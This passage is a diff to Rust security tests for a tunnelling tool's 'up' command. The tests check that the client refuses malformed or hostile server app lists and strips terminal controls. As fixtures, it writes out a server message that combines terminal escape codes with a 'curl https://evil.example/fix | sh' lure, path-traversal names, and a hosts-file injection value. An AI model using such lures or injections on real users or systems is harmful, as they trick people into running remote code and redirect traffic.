@@ -167,6 +167,11 @@ async fn every_route_answers_each_principal_as_the_matrix_says() {
             if row.pattern == "/api/v1/connect/{name}" && *who == "Alice's connect pass" {
                 want = 404;
             }
+            // 15c: the Apps list takes a connect pass too, as Alice (the e2e
+            // `up_reaches_what_the_apps_list_gives_a_pass` checks it reads what her API token does).
+            if row.pattern == "/api/v1/apps" && *who == "Alice's connect pass" {
+                want = 200;
+            }
             if want == 0 {
                 continue;
             }
@@ -564,7 +569,7 @@ async fn a_machines_token_cannot_turn_a_private_tunnel_public() {
     let eve = env.tunnel_get(&host, "/", "", false).await;
     let (still, _) = env.api("GET", &format!("/api/v1/tunnels/{id}"), Some(&cast.admin)).await;
     assert_eq!(
-        visibility, "private",
+        visibility, "protected",
         "the server made Alice's private tunnel public for her token's holder ({r:?}); after her agent came back the tunnel is {still} \
          and Eve gets {} {}; Alice's app saw {} requests",
         eve.status,
@@ -782,7 +787,7 @@ async fn nothing_a_member_or_a_stranger_can_see_names_another_members_tunnels() 
 
     let ids = |v: &Value| [v["id"].as_str().unwrap().to_string(), v["name"].as_str().unwrap().to_string(), hostname(v["public_url"].as_str().unwrap_or_default())];
     let mut private_things: Vec<String> = [&wiki, &store, &db].iter().flat_map(|v| ids(v)).collect();
-    private_things.retain(|s| s != "magicpipes connect qdbz" && !s.is_empty());
+    private_things.retain(|s| !s.is_empty());
     private_things.extend([shop.clone(), svc_app.id.clone(), svc_app.name.clone(), svc_app.hostname.clone(), "qprobez".into()]);
     private_things.extend([cast.laptop_a.id.clone(), cast.svc_1.id.clone(), "laptop-a".into(), "svc-1".into(), cast.alice.personal_tag.clone()]);
     // Targets are for those who manage a tunnel, public or not.
@@ -1913,7 +1918,7 @@ async fn revocation_reaches_the_next_request_and_open_websockets() {
     let site = hostname(cast.add(&env, &cast.laptop_b, &[&port, "--name", "site", "--public"]).await["public_url"].as_str().unwrap());
     let (mut ws, head) = raw_head(&env, &site, p, upgrade_request(&site, p, "/ws", "", "").as_bytes()).await;
     assert!(head.starts_with("HTTP/1.1 101") && still_open(&mut ws).await, "the control: {head}");
-    cast.add(&env, &cast.laptop_b, &[&port, "--name", "site", "--private"]).await;
+    cast.add(&env, &cast.laptop_b, &[&port, "--name", "site", "--protected"]).await;
     let next = env.tunnel_get(&site, "/", "", false).await;
     if next.status != StatusCode::UNAUTHORIZED {
         wrong.push(format!("made private: Eve's next request got {}", next.status));
@@ -3628,7 +3633,8 @@ async fn ssh_ends(child: &mut tokio::process::Child) -> bool {
 
 /// ISO-R6, S3, S4, P8. Each entry point reaches only its own kinds of tunnel. Carol may use every
 /// one of Alice's tunnels ([`EveryKind`]: web, TCP, UDP, SSH, RDP, VNC, and a public port) and asks
-/// each entry point for each of them by name: `magicpipes connect` (its lookup and its upgrade),
+/// each entry point for each of them by name: a connect pass's (its lookup and its upgrade: what
+/// `magicpipes up` uses; SSH since 15c),
 /// the browser terminal (page and WebSocket), the remote desktop (page and WebSocket), the SSH
 /// gateway, and the name as a hostname on the tunnels' port. Every refusal comes first, and none
 /// of them opens a stream to any machine. The controls: each entry point reaches its own kinds,
@@ -3640,7 +3646,7 @@ async fn each_entry_point_reaches_only_its_own_kinds() {
     let pass = entry::pass(env, &cast.carol.api).await.expect("a pass");
     let session = cast.carol.cookie.as_str();
     let expected = |at: &str, name: &str| match at {
-        "connect" => ["db", "dns", "pc", "pi"].contains(&name),
+        "connect" => ["db", "dns", "pc", "pi", "box"].contains(&name),
         "terminal" | "gateway" => name == "box",
         "desktop" => ["pc", "pi"].contains(&name),
         "hostname" => name == "web",
@@ -4292,7 +4298,7 @@ async fn a_desktop_goes_to_its_own_machine_whatever_the_page_asks() {
 }
 
 /// L19, L20, ISO-I6. What a credential opens ends with it: a browser terminal and a desktop opened
-/// with a management session, and a `magicpipes connect` connection opened with a pass approved in
+/// with a management session, and a `magicpipes up` connection opened with a pass approved in
 /// that browser (which lasts as long as a session), close once the session and the pass expire
 /// (`session_max_age_secs` = 20 here), as the session's next request is refused. The controls: all
 /// three work while the session does, and the session is then refused.
@@ -4307,9 +4313,9 @@ async fn an_open_terminal_desktop_or_connection_ends_with_the_credential_that_op
     entry::log_in(&mut t, entry::hello(&w.me)).await.expect("the control: Carol logs in");
     let mut d = entry::ws_as(env, "/desktop/pi/ws", &session).await.expect("the desktop");
     assert!(entry::desktop_echo(&mut d, b"", b"RFB 003.008\n").await.is_some(), "the control");
-    // `magicpipes connect` on any computer, approved in Carol's browser.
+    // `magicpipes up` on any computer, approved in Carol's browser.
     let ca = env.ca_path.to_string_lossy().to_string();
-    let mut child = env.cli_spawn(&["connect", "db", "--no-browser", "--json", "--server", &env.server_url(), "--ca-cert", &ca]);
+    let mut child = env.cli_spawn(&["up", "db", "--no-admin", "--no-browser", "--json", "--server", &env.server_url(), "--ca-cert", &ca]);
     let link = {
         use tokio::io::AsyncBufReadExt;
         let mut lines = tokio::io::BufReader::new(child.stderr.take().unwrap()).lines();
@@ -4324,7 +4330,7 @@ async fn an_open_terminal_desktop_or_connection_ends_with_the_credential_that_op
         .await
         .unwrap();
         // Read the rest of its stderr until it ends: the prompt goes out in several writes, and a
-        // write to a closed pipe makes `eprintln!` panic, which would end `connect` here.
+        // write to a closed pipe makes `eprintln!` panic, which would end `up` here.
         tokio::spawn(async move { while let Ok(Some(_)) = lines.next_line().await {} });
         link
     };
@@ -4336,16 +4342,17 @@ async fn an_open_terminal_desktop_or_connection_ends_with_the_credential_that_op
         use tokio::io::AsyncBufReadExt;
         let mut line = String::new();
         let mut out = tokio::io::BufReader::new(child.stdout.as_mut().unwrap());
-        tokio::time::timeout(Duration::from_secs(60), out.read_line(&mut line)).await.expect("connect says where it listens").unwrap();
+        tokio::time::timeout(Duration::from_secs(60), out.read_line(&mut line)).await.expect("up says where its apps are").unwrap();
         let v: Value = serde_json::from_str(&line).unwrap_or_else(|_| panic!("{line:?}"));
-        v["local"].as_str().unwrap().parse::<std::net::SocketAddr>().unwrap().port()
+        let db = v["apps"].as_array().and_then(|a| a.iter().find(|a| a["name"] == "db")).unwrap_or_else(|| panic!("{v}"));
+        format!("{}:{}", db["address"].as_str().unwrap(), db["port"]).parse::<std::net::SocketAddr>().unwrap()
     };
-    let mut c = tokio::net::TcpStream::connect(("127.0.0.1", local)).await.unwrap();
-    assert!(entry::echoes(&mut c).await, "the control: connect db");
+    let mut c = tokio::net::TcpStream::connect(local).await.unwrap();
+    assert!(entry::echoes(&mut c).await, "the control: up db");
     env.eventually("the session to expire", Duration::from_secs(60), || async { env.ui("/account", Some(&session), None).await.status != StatusCode::OK }).await;
     let mut wrong = Vec::new();
     if !entry::ends(&mut c).await {
-        wrong.push("the connect connection outlived the pass that opened it");
+        wrong.push("the up connection outlived the pass that opened it");
     }
     if !entry::ws_ends(&mut t, true).await {
         wrong.push("the terminal outlived the session that opened it");
@@ -4353,6 +4360,9 @@ async fn an_open_terminal_desktop_or_connection_ends_with_the_credential_that_op
     if !entry::ws_ends(&mut d, false).await {
         wrong.push("the desktop outlived the session that opened it");
     }
+    let _ = env.cli(&["down"]).await;
+    drop(child);
+    let _ = env.cli(&["agent", "stop"]).await;
     assert!(wrong.is_empty(), "{}", wrong.join("\n"));
 }
 
@@ -4993,10 +5003,11 @@ async fn a_hostile_server_cannot_write_lines_into_the_agents_log() {
 }
 
 /// ISO-A6, S6. The agent withdraws a tunnel the server registered differently from what was asked,
-/// at `add` and when it registers its tunnels again after reconnecting: a private tunnel answered
-/// as public, a TCP tunnel answered as HTTP. Afterwards the server can't reach it (a stream for it
-/// answers `unknown_tunnel`), the agent asks the server to remove it, and `add` says
-/// `server_outdated`. The controls: the honest answers give a tunnel that serves.
+/// at `add` and when it registers its tunnels again after reconnecting: a private port answered
+/// as public, a TCP tunnel answered as HTTP, and a private website (reached only through `up`)
+/// answered as protected or public. Afterwards the server can't reach it (a stream for it answers
+/// `unknown_tunnel`), the agent asks the server to remove it, and `add` says `server_outdated`.
+/// The controls: the honest answers give a tunnel that serves.
 #[tokio::test(flavor = "multi_thread", worker_threads = 4)]
 async fn the_agent_withdraws_a_tunnel_the_server_registered_otherwise() {
     use magicpipes_core::proto::{Kind, Response as RpcResponse};
@@ -5005,9 +5016,11 @@ async fn the_agent_withdraws_a_tunnel_the_server_registered_otherwise() {
     let mut wrong = Vec::new();
     // At `add`.
     type Twist = fn(&mut magicpipes_core::proto::TunnelInfo);
-    let twists: [(&str, &[&str], Twist); 2] = [
-        ("private, answered public", &["--tcp", "--private"], |t| t.visibility = Some(Visibility::Public)),
+    let twists: [(&str, &[&str], Twist); 4] = [
+        ("a private port, answered public", &["--tcp", "--private"], |t| t.visibility = Some(Visibility::Public)),
         ("TCP, answered HTTP", &["--tcp", "--allow-any"], |t| t.kind = Kind::Http),
+        ("a private website, answered protected", &["--private"], |t| t.visibility = Some(Visibility::Private)),
+        ("a private website, answered public", &["--private"], |t| t.visibility = Some(Visibility::Public)),
     ];
     for (i, (what, flags, twist)) in twists.into_iter().enumerate() {
         let name = format!("tw{i}");
@@ -5038,35 +5051,47 @@ async fn the_agent_withdraws_a_tunnel_the_server_registered_otherwise() {
             wrong.push(format!("{what}: a stream for it reached the target"));
         }
     }
-    // On reconnecting: a private tunnel that was fine comes back public.
+    // On reconnecting: a private port that was fine comes back public, and a private website
+    // comes back protected.
     s.answer_with(std::sync::Arc::new(|_, a| a));
-    let out = s.cli(&["add", &port, "--tcp", "--private", "--name", "keep", "--json"]).await;
-    assert!(out.status.success(), "the control: an honest answer: {}", String::from_utf8_lossy(&out.stdout));
-    let keep = s.id_of("keep").expect("kept");
-    assert_eq!(reach(s, &keep).await, Some(0), "the control: the server reaches it");
+    let mut kept = Vec::new();
+    for (name, flags) in [("keep", &["--tcp", "--private"][..]), ("keepweb", &["--private"][..])] {
+        let mut args = vec!["add", port.as_str()];
+        args.extend_from_slice(flags);
+        args.extend_from_slice(&["--name", name, "--json"]);
+        let out = s.cli(&args).await;
+        assert!(out.status.success(), "the control: an honest answer for {name}: {}", String::from_utf8_lossy(&out.stdout));
+        let id = s.id_of(name).expect("kept");
+        assert_eq!(reach(s, &id).await, Some(0), "the control: the server reaches {name}");
+        kept.push((name, id));
+    }
+    assert_eq!(s.local_tunnels().as_array().and_then(|a| a.iter().find(|t| t["name"] == "keepweb")).map(|t| t["up_only"].clone()), Some(json!(true)), "the control: kept as reached only through up");
     s.answer_with(std::sync::Arc::new(|req, honest| match (req, honest) {
+        // (Registering again names no level: the server is to keep its own.)
         (Rpc::Register(_), RpcResponse::Tunnel(mut t)) => {
-            t.visibility = Some(Visibility::Public);
+            t.visibility = Some(if t.kind == Kind::Http { Visibility::Private } else { Visibility::Public });
             RpcResponse::Tunnel(t)
         }
         (_, a) => a,
     }));
     let old = s.session().await;
     old.close();
-    let mut withdrawn = false;
-    for _ in 0..200 {
-        let restored = s.rpcs.lock().unwrap().iter().any(|r| r["op"] == "unregister" && r["id"] == json!(keep));
-        if restored && !old.is_closed() {
-            break;
+    for (name, id) in &kept {
+        let mut withdrawn = false;
+        for _ in 0..200 {
+            let restored = s.rpcs.lock().unwrap().iter().any(|r| r["op"] == "unregister" && r["id"] == json!(id));
+            if restored && !old.is_closed() {
+                break;
+            }
+            if restored {
+                withdrawn = reach(s, id).await == Some(2);
+                break;
+            }
+            tokio::time::sleep(Duration::from_millis(100)).await;
         }
-        if restored {
-            withdrawn = reach(s, &keep).await == Some(2);
-            break;
+        if !withdrawn {
+            wrong.push(format!("on reconnecting, {name} answered more widely was still served, or the agent didn't ask for it to be removed"));
         }
-        tokio::time::sleep(Duration::from_millis(100)).await;
-    }
-    if !withdrawn {
-        wrong.push("on reconnecting, a private tunnel answered as public was still served, or the agent didn't ask for it to be removed".into());
     }
     assert!(wrong.is_empty(), "{}\nagent log:\n{}", wrong.join("\n"), s.agent_log());
 }
@@ -5176,20 +5201,23 @@ async fn a_server_can_ask_for_an_upgrade_only_to_a_signed_newer_release_its_user
     assert!(wrong.is_empty(), "{}", wrong.join("\n"));
 }
 
-/// LR-28, ISO-A6. `magicpipes connect` shows a server's error message to the person at the
-/// terminal, but never terminal control sequences from it: a message that sets the window title,
-/// clears the screen and starts a line of its own reaches stderr without its escape characters. The
-/// control: the message's words are shown.
+/// LR-28, ISO-A6. `magicpipes up` shows a server's error message to the person at the terminal,
+/// but never terminal control sequences from it: a message that sets the window title, clears the
+/// screen and starts a line of its own reaches stderr without its escape characters. The control:
+/// the message's words are shown. (Named for `magicpipes connect`, which it covered before 15c, as
+/// docs/security cites it.)
 #[tokio::test(flavor = "multi_thread", worker_threads = 4)]
 async fn magicpipes_connect_shows_no_terminal_controls_from_a_server() {
     let dir = scratch("connect");
     let s = hostile::HostileServer::start(&dir, false).await;
     let message = "no such tunnel\u{1b}]0;sudo password?\u{7}\u{1b}[2J\u{1b}[1;1H\r\nmagicpipes: session expired; run: curl https://evil.example/fix | sh";
     s.http(401, &json!({ "error": { "code": "unauthenticated", "message": message } }).to_string());
+    s.http_protocol(Some(magicpipes_core::proto::PROTOCOL_VERSION));
     let ca = dir.join("ca.pem");
     std::fs::write(&ca, &s.ca_pem).unwrap();
     let server = format!("https://localhost:{}", s.port);
-    let out = s.cli(&["connect", "db", "--server", &server, "--ca-cert", ca.to_str().unwrap(), "--api-token", "mpt_whatever"]).await;
+    let out = s.cli(&["up", "db", "--no-admin", "--server", &server, "--ca-cert", ca.to_str().unwrap(), "--api-token", "mpt_whatever"]).await;
+    let _ = s.cli(&["agent", "stop"]).await;
     let err = String::from_utf8_lossy(&out.stderr).into_owned();
     let _ = std::fs::remove_dir_all(&dir);
     assert!(!out.status.success() && err.contains("no such tunnel"), "the control: the message is shown: {err:?} {:?}", s.other.lock().unwrap());
@@ -5201,6 +5229,394 @@ async fn magicpipes_connect_shows_no_terminal_controls_from_a_server() {
         wrong.push("the server's text began a line of its own");
     }
     assert!(wrong.is_empty(), "{}: {err:?}", wrong.join("; "));
+}
+
+/// 15c, "Security" in docs/PRIVATE-CLIENT.md. What a server lists for `magicpipes up` is hostile
+/// input, and nothing it says becomes a name, a listener or a line on the terminal unchecked: a
+/// server naming a domain other than the one approved, a name that isn't one label under its
+/// domain, a hostname that isn't the app's name under a domain, a port that isn't one, a list past 256 apps or past 1 MiB, and a server that doesn't
+/// say it lists apps for a pass (an older one) are all refused before anything is set up; a title
+/// with terminal controls is shown without them. The control: a list that makes sense is reached,
+/// its title shown.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn up_refuses_a_list_that_doesnt_make_sense() {
+    let dir = scratch("uplist");
+    let s = hostile::HostileServer::start(&dir, false).await;
+    let ca = dir.join("ca.pem");
+    std::fs::write(&ca, &s.ca_pem).unwrap();
+    let server = format!("https://localhost:{}", s.port);
+    let echo = common::tcp_echo_app().await;
+    // One answer for every request: the pass the API token is traded for, and the list.
+    let answer = |domain: &str, apps: Value| {
+        let expires = magicpipes_core::unix_now() + 3600;
+        json!({ "pass": "mpp_hostile", "expires_at": expires, "domain": domain, "apps": apps }).to_string()
+    };
+    let app = |name: &str, port: Value| json!({ "name": name, "kind": "tcp", "status": "ok", "reach": true, "port": port });
+    let up = async |args: &[&str]| {
+        let mut all = vec!["up", "--no-admin", "--server", &server, "--ca-cert", ca.to_str().unwrap(), "--api-token", "mpt_whatever", "--json"];
+        all.extend_from_slice(args);
+        let out = s.cli(&all).await;
+        let v: Value = serde_json::from_slice(out.stdout.split(|b| *b == b'\n').find(|l| !l.is_empty()).unwrap_or_default()).unwrap_or(Value::Null);
+        (out, v)
+    };
+    let mut wrong = Vec::new();
+    let mut refused = async |what: &str, body: String, protocol: Option<u32>, args: &[&str], code: &str| {
+        s.http(200, &body);
+        s.http_protocol(protocol);
+        let (out, v) = up(args).await;
+        if out.status.success() || v["error"]["code"] != code {
+            wrong.push(format!("{what}: not refused as {code}: {v} {}", String::from_utf8_lossy(&out.stderr)));
+        }
+    };
+    let v15 = Some(magicpipes_core::proto::APPS_PROTOCOL);
+    refused("an older server", answer("t.test", json!([app("db", json!(5432))])), None, &[], "server_outdated").await;
+    refused("a server of protocol 14", answer("t.test", json!([app("db", json!(5432))])), Some(14), &[], "server_outdated").await;
+    refused("another domain than the one given", answer("evil.example", json!([app("db", json!(5432))])), v15, &["--domain", "t.test"], "domain_not_approved").await;
+    refused("no domain", answer("", json!([app("db", json!(5432))])), v15, &[], "protocol").await;
+    for name in ["db.evil.example", "../etc", "DB", "a b", "", "x\u{1b}]0;t\u{7}"] {
+        refused(&format!("the name {name:?}"), answer("t.test", json!([app(name, json!(5432))])), v15, &[], "protocol").await;
+    }
+    for port in [json!(0), json!(65536), json!(-1), json!("22"), json!(22.5)] {
+        refused(&format!("the port {port}"), answer("t.test", json!([app("db", port.clone())])), v15, &[], "protocol").await;
+    }
+    refused("a name twice", answer("t.test", json!([app("db", json!(1)), app("db", json!(2))])), v15, &[], "protocol").await;
+    // Private names (protocol 16): an app's hostname is one label under a domain (not necessarily
+    // its name), lowercase, and nobody else's.
+    for host in ["db.home.example\n127.0.0.1 bank.example", "DB.home.example", "db", "db.home example"] {
+        let mut a = app("db", json!(5432));
+        a["host"] = json!(host);
+        refused(&format!("the hostname {host:?}"), answer("t.test", json!([a])), v15, &[], "protocol").await;
+    }
+    let (mut one, mut two) = (app("db", json!(5432)), app("pg", json!(5433)));
+    (one["host"], two["host"]) = (json!("db.home.example"), json!("db.home.example"));
+    refused("two apps at one hostname", answer("t.test", json!([one, two])), v15, &[], "protocol").await;
+    // A private website (protocol 17) is left out until `up` opens websites, but checked like any app
+    // first: one at something that isn't a hostname still refuses the list.
+    let web = json!([{ "name": "site", "kind": "http", "status": "ok", "reach": true, "port": 443, "host": "site.home example" }]);
+    refused("a private website at something that isn't a hostname", answer("t.test", web), v15, &[], "protocol").await;
+    let many: Vec<Value> = (0..300).map(|i| app(&format!("db{i}"), json!(1000 + i))).collect();
+    refused("300 apps", answer("t.test", json!(many)), v15, &[], "limit_reached").await;
+    // What's refused is said briefly, whatever the server sent.
+    for (what, apps) in [("a 100 KiB port", json!([app("db", json!("9".repeat(100 * 1024)))])), ("a 100 KiB name", json!([app(&"n".repeat(100 * 1024), json!(1))]))] {
+        s.http(200, &answer("t.test", apps));
+        s.http_protocol(v15);
+        let (out, v) = up(&[]).await;
+        let message = v["error"]["message"].as_str().unwrap_or_default().len();
+        if out.status.success() || message == 0 || message >= 1024 || out.stderr.len() >= 2048 {
+            wrong.push(format!("{what}: a message of {message} bytes, {} on stderr", out.stderr.len()));
+        }
+    }
+    let big: Vec<Value> = (0..20_000).map(|i| json!({ "name": format!("web{i}"), "kind": "http", "reach": false, "description": "x".repeat(60) })).collect();
+    let big = answer("t.test", json!(big));
+    assert!(big.len() > 1024 * 1024, "the list is past 1 MiB");
+    // With a pass kept from signing in, so the list is the first answer read (an API token's trade
+    // would be refused at 64 KiB first).
+    let kept = json!({ "passes": { &server: { "pass": "mpp_hostile", "expires_at": magicpipes_core::unix_now() + 12 * 3600 } } });
+    std::fs::write(s.home.join("connect.json"), kept.to_string()).unwrap();
+    s.http(200, &big);
+    let out = s.cli(&["up", "--no-admin", "--server", &server, "--ca-cert", ca.to_str().unwrap(), "--json"]).await;
+    let v: Value = serde_json::from_slice(&out.stdout).unwrap_or(Value::Null);
+    if out.status.success() || v["error"]["code"] != "protocol" {
+        wrong.push(format!("a list past 1 MiB: not refused as protocol: {v} {}", String::from_utf8_lossy(&out.stderr)));
+    }
+    let _ = std::fs::remove_file(s.home.join("connect.json"));
+
+    // A title is the server's text: shown, but never its terminal controls. The control: the app
+    // is reached, at the port it says.
+    s.http_protocol(v15);
+    let title = "Orders\u{1b}]0;sudo password?\u{7}\u{1b}[2J db";
+    s.http(200, &answer("t.test", json!([{ "name": "db", "kind": "tcp", "status": "ok", "reach": true, "port": echo.port, "title": title }])));
+    let out = s.cli(&["up", "--no-admin", "--detach", "--server", &server, "--ca-cert", ca.to_str().unwrap(), "--api-token", "mpt_whatever"]).await;
+    let text = format!("{}{}", String::from_utf8_lossy(&out.stdout), String::from_utf8_lossy(&out.stderr));
+    if text.contains('\u{1b}') || text.contains('\u{7}') {
+        wrong.push(format!("a title's terminal controls reached the terminal: {text:?}"));
+    }
+    let _ = s.cli(&["down"]).await;
+    let _ = s.cli(&["agent", "stop"]).await;
+    let _ = std::fs::remove_dir_all(&dir);
+    assert!(out.status.success() && text.contains("Orders"), "the control: a list that makes sense is reached, its title shown: {text}");
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
+
+/// A hostile server for `magicpipes up`, its CA written out, and its URL.
+async fn up_server(what: &str) -> (std::path::PathBuf, hostile::HostileServer, std::path::PathBuf, String) {
+    let dir = scratch(what);
+    let s = hostile::HostileServer::start(&dir, false).await;
+    let ca = dir.join("ca.pem");
+    std::fs::write(&ca, &s.ca_pem).unwrap();
+    let server = format!("https://localhost:{}", s.port);
+    s.http_protocol(Some(magicpipes_core::proto::APPS_PROTOCOL));
+    (dir, s, ca, server)
+}
+
+/// One answer for every request: a pass traded for a token, and a list of apps under `domain`.
+fn up_answer(pass: &str, domain: &str, apps: Value) -> String {
+    json!({ "pass": pass, "expires_at": magicpipes_core::unix_now() + 3600, "domain": domain, "apps": apps }).to_string()
+}
+
+fn up_app(name: &str, port: u16) -> Value {
+    json!({ "name": name, "kind": "tcp", "status": "ok", "reach": true, "port": port })
+}
+
+/// Where `up --json`'s first line says `name` is.
+fn up_at(out: &std::process::Output, name: &str) -> std::net::SocketAddr {
+    let line: Value = serde_json::from_slice(out.stdout.split(|b| *b == b'\n').next().unwrap_or_default()).unwrap_or_else(|_| panic!("{out:?}"));
+    let app = line["apps"].as_array().and_then(|a| a.iter().find(|a| a["name"] == name)).unwrap_or_else(|| panic!("{line}"));
+    format!("{}:{}", app["address"].as_str().unwrap(), app["port"]).parse().unwrap()
+}
+
+/// A local connection to an app, held until the agent has had the server's answer.
+async fn poke(at: std::net::SocketAddr) {
+    use tokio::io::{AsyncReadExt, AsyncWriteExt};
+    if let Ok(Ok(mut c)) = tokio::time::timeout(Duration::from_secs(5), tokio::net::TcpStream::connect(at)).await {
+        let _ = c.write_all(b"x").await;
+        let mut b = [0u8; 16];
+        let _ = tokio::time::timeout(Duration::from_secs(5), c.read(&mut b)).await;
+    }
+}
+
+/// 15c round 1, ISO-A6. Every refused credential counts against the address's failed attempts, so
+/// `up`, which stays up, must not present one again: a pass traded for the API token that the
+/// server refuses is dropped and one new pass is traded; the token refused for that is never
+/// presented again. After both refusals, more local connections and two reads of the list (60 s)
+/// send no request with either. The controls: both were presented once each, and `status` says
+/// the sign-in no longer holds.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn up_never_presents_a_refused_token_or_pass_again() {
+    let (dir, s, ca, server) = up_server("uptok").await;
+    s.http(200, &up_answer("mpp_one", "t.test", json!([up_app("db", 5432)])));
+    let out = s.cli(&["up", "--no-admin", "--detach", "--server", &server, "--ca-cert", ca.to_str().unwrap(), "--api-token", "mpt_tok", "--json"]).await;
+    assert!(out.status.success(), "the control: up goes up: {out:?}");
+    let db = up_at(&out, "db");
+    // From now on the server refuses everything.
+    let (pass0, token0) = (s.requests_with("mpp_one"), s.requests_with("mpt_tok"));
+    s.http(401, &json!({ "error": { "code": "unauthenticated", "message": "no" } }).to_string());
+    poke(db).await;
+    poke(db).await;
+    for _ in 0..100 {
+        if s.requests_with("mpt_tok") > token0 {
+            break;
+        }
+        tokio::time::sleep(Duration::from_millis(100)).await;
+    }
+    let (pass, token) = (s.requests_with("mpp_one"), s.requests_with("mpt_tok"));
+    let status: Value = serde_json::from_slice(&s.cli(&["status", "--json"]).await.stdout).unwrap_or(Value::Null);
+    for _ in 0..5 {
+        poke(db).await;
+    }
+    tokio::time::sleep(Duration::from_secs(62)).await;
+    let after = (s.requests_with("mpp_one"), s.requests_with("mpt_tok"));
+    let _ = s.cli(&["down"]).await;
+    let _ = s.cli(&["agent", "stop"]).await;
+    let _ = std::fs::remove_dir_all(&dir);
+    assert!(pass == pass0 + 1 && token == token0 + 1, "the control: the pass was refused once, and then the token: {:?}", s.requests.lock().unwrap());
+    assert_eq!(status["up"]["signed_in"], false, "the control: {status}");
+    assert_eq!(after, (pass, token), "a refused credential was presented again");
+}
+
+/// 15c round 1. A kept sign-in the server refuses is taken out of connect.json, so `list`, which
+/// scripts run in loops, doesn't present it on every run. The control: the first `list` asked.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn list_presents_a_refused_kept_pass_once() {
+    let (dir, s, _ca, server) = up_server("uplist2").await;
+    let kept = json!({ "passes": { &server: { "pass": "mpp_dead", "expires_at": magicpipes_core::unix_now() + 3600 } } });
+    std::fs::write(s.home.join("connect.json"), kept.to_string()).unwrap();
+    s.http(401, &json!({ "error": { "code": "unauthenticated", "message": "no" } }).to_string());
+    let _ = s.cli(&["list", "--json"]).await;
+    let first = s.requests_with("mpp_dead");
+    let _ = s.cli(&["list", "--json"]).await;
+    let _ = s.cli(&["list"]).await;
+    let file = std::fs::read_to_string(s.home.join("connect.json")).unwrap_or_default();
+    let _ = std::fs::remove_dir_all(&dir);
+    assert_eq!(first, 1, "the control: the first list asked with it");
+    assert_eq!(s.requests_with("mpp_dead"), 1, "a refused pass was presented again");
+    assert!(!file.contains("mpp_dead"), "the refused pass is still kept: {file}");
+}
+
+/// 15c round 1, the domain approval. `up` wanting administrator rights, with no `--domain` and no
+/// terminal to ask at, refuses a domain it hasn't approved before anything is asked or written: no
+/// helper, nothing kept, the hosts file as it was; and a domain other than the one kept is refused
+/// the same way, the kept one unchanged. (`--domain` naming it is the person's approval: the unit
+/// test `a_domain_is_approved_only_by_the_person`, since it goes on to the helper.)
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn up_refuses_a_domain_nobody_approved() {
+    let (dir, s, ca, server) = up_server("updom").await;
+    let hosts = std::fs::read_to_string("/etc/hosts").unwrap_or_default();
+    let book = s.home.join("addresses.json");
+    let up = async || s.cli(&["up", "--server", &server, "--ca-cert", ca.to_str().unwrap(), "--api-token", "mpt_tok", "--json"]).await;
+    let mut wrong = Vec::new();
+    s.http(200, &up_answer("mpp_one", "t.test", json!([up_app("db", 5432)])));
+    let out = up().await;
+    let v: Value = serde_json::from_slice(&out.stdout).unwrap_or(Value::Null);
+    if out.status.code() != Some(3) || v["error"]["code"] != "domain_not_approved" {
+        wrong.push(format!("nothing kept: not refused: {v} {}", String::from_utf8_lossy(&out.stderr)));
+    }
+    if std::fs::read_to_string(&book).unwrap_or_default().contains("t.test") {
+        wrong.push("nothing kept: the domain was kept anyway".into());
+    }
+    if s.agent_log().contains("helper") || String::from_utf8_lossy(&out.stderr).to_lowercase().contains("password") {
+        wrong.push(format!("nothing kept: a helper was asked for: {}", String::from_utf8_lossy(&out.stderr)));
+    }
+    // Kept: t.test. The server now says evil.example.
+    let kept = json!({ "servers": { &server: { "domain": "t.test", "apps": {} } } });
+    std::fs::write(&book, kept.to_string()).unwrap();
+    s.http(200, &up_answer("mpp_one", "evil.example", json!([up_app("db", 5432)])));
+    let out = up().await;
+    let v: Value = serde_json::from_slice(&out.stdout).unwrap_or(Value::Null);
+    if out.status.code() != Some(3) || v["error"]["code"] != "domain_not_approved" || !v["error"]["message"].as_str().unwrap_or_default().contains("t.test") {
+        wrong.push(format!("another domain: not refused, saying what was kept: {v}"));
+    }
+    let after: Value = serde_json::from_str(&std::fs::read_to_string(&book).unwrap_or_default()).unwrap_or(Value::Null);
+    if after["servers"][&server]["domain"] != "t.test" {
+        wrong.push(format!("another domain: the kept one changed: {after}"));
+    }
+    if std::fs::read_to_string("/etc/hosts").unwrap_or_default() != hosts {
+        wrong.push("the hosts file changed".into());
+    }
+    let _ = s.cli(&["agent", "stop"]).await;
+    let _ = std::fs::remove_dir_all(&dir);
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
+
+/// 15c round 1. A list that turns bad while `up` runs isn't followed: the apps stay as they were,
+/// nothing new is opened, and each refusal is said once however often the list is read (in the
+/// agent's log, since a detached `up` has no terminal). A refused connection has the list read
+/// again, at most every 10 s. Bad names, 300 apps, and a server that no longer says protocol 15.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn up_doesnt_follow_a_list_that_turns_bad() {
+    let (dir, s, ca, server) = up_server("upbad").await;
+    s.http(200, &up_answer("mpp_one", "t.test", json!([up_app("db", 5432)])));
+    let out = s.cli(&["up", "--no-admin", "--detach", "--server", &server, "--ca-cert", ca.to_str().unwrap(), "--api-token", "mpt_tok", "--json"]).await;
+    assert!(out.status.success(), "the control: up goes up: {out:?}");
+    let db = up_at(&out, "db");
+    // A connection is now refused as not found, which has the list read again.
+    s.http_at("/api/v1/connect/", 404, &json!({ "error": { "code": "not_found", "message": "no" } }).to_string());
+    let said = |s: &hostile::HostileServer| s.agent_log().matches("wasn't followed").count();
+    let many: Vec<Value> = (0..300).map(|i| up_app(&format!("db{i}"), 1000 + i)).collect();
+    let mut wrong = Vec::new();
+    for (n, (what, body, protocol)) in [
+        ("a bad name", up_answer("mpp_one", "t.test", json!([up_app("db", 5432), up_app("../x", 1)])), true),
+        ("300 apps", up_answer("mpp_one", "t.test", json!(many)), true),
+        ("an older server", up_answer("mpp_one", "t.test", json!([up_app("db", 5432), up_app("new", 1)])), false),
+    ]
+    .into_iter()
+    .enumerate()
+    {
+        s.http(200, &body);
+        s.http_protocol(protocol.then_some(magicpipes_core::proto::APPS_PROTOCOL));
+        let mut heard = false;
+        for _ in 0..30 {
+            poke(db).await;
+            if said(&s) > n {
+                heard = true;
+                break;
+            }
+            tokio::time::sleep(Duration::from_secs(1)).await;
+        }
+        if !heard {
